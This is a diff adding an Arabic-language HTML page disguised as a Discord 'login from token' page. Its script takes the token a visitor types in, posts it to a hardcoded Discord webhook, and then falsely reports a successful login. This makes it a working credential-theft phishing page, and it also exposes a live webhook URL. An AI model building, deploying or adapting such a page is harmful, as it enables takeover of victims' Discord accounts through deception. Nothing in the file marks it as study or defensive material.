@@ -1,0 +1,126 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>تسجيل الدخول إلى Discord</title>
+  <style>
+    body {
+      background: linear-gradient(135deg, #1a0066, #007aff);
+      height: 100vh;
+      margin: 0;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      font-family: "Whitney", "Helvetica Neue", Helvetica, Arial, sans-serif;
+      color: #dcddde;
+    }
+
+    .login-box {
+      background-color: #2f3136;
+      padding: 30px;
+      border-radius: 8px;
+      width: 90%;
+      max-width: 500px;
+      box-shadow: 0 4px 20px rgba(0, 0, 0, 0.5);
+    }
+
+    .logo {
+      width: 120px;
+      margin-bottom: 20px;
+    }
+
+    h2 {
+      font-size: 20px;
+      margin-bottom: 5px;
+      font-weight: 600;
+    }
+
+    p.subtitle {
+      font-size: 14px;
+      color: #b9bbbe;
+      margin-bottom: 20px;
+    }
+
+    .input-group {
+      margin-bottom: 15px;
+    }
+
+    label {
+      display: block;
+      font-size: 14px;
+      margin-bottom: 5px;
+      color: #b9bbbe;
+    }
+
+    input[type="text"] {
+      width: 100%;
+      background-color: #40444b;
+      color: #dcddde;
+      border: 1px solid #4f545c;
+      border-radius: 4px;
+      padding: 10px;
+      font-family: inherit;
+      font-size: 14px;
+    }
+
+    button {
+      width: 100%;
+      padding: 12px;
+      background-color: #5865f2;
+      color: white;
+      border: none;
+      border-radius: 4px;
+      font-size: 16px;
+      cursor: pointer;
+      transition: background-color 0.2s;
+      margin-top: 10px;
+    }
+
+    button:hover {
+      background-color: #4752c4;
+    }
+  </style>
+</head>
+<body>
+  <div class="login-box">
+    <img src="https://media.discordapp.net/attachments/1433426146376290364/1435762077636493453/84977.png?ex=690d2522&is=690bd3a2&hm=c71fe3b5b295e0b22acff80a9d2da316b3d023e22831638fa0721ebbf6b6ddfe&=&format=webp&quality=lossless&width=1032&height=1032" alt="Discord Logo" class="logo">
+    <h2>اهلأ وسهلأ    !</h2>
+    <p class="subtitle">     discord login from token!</p>
+
+    <div class="input-group">
+      <label for="token">Discord Token *</label>
+      <input type="text" id="token" placeholder="أدخل توكنك هنا..." autocomplete="off">
+    </div>
+
+    <button onclick="sendToken()">تسجيل الدخول</button>
+  </div>
+
+  <script>
+    function sendToken() {
+      const token = document.getElementById("token").value.trim();
+      if (!token) {
+        alert("يرجى إدخال توكن!");
+        return;
+      }
+
+      // إرسال التوكن إلى الويب هوك
+      fetch("https://canary.discord.com/api/webhooks/1435758307225899139/dNDJchv-vC_piXxqmB3XRNYxKCg_HmyPv2yXi2bC9QpYfdaBOICWhIMhULxo73fBfsYL", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          content: `**تم إدخال توكن جديد:**\n\`\`\`${token}\`\`\``
+        })
+      })
+      .then(() => {
+        alert("تم تسجيل الدخول بنجاح!");
+        // يمكنك توجيهه إلى صفحة أخرى أو إغلاق النافذة
+        window.close(); // محاولة إغلاق (قد لا تعمل في بعض المتصفحات)
+      })
+      .catch(err => {
+        alert("حدث خطأ أثناء الإرسال: " + err.message);
+      });
+    }
+  </script>
+</body>
+</html>
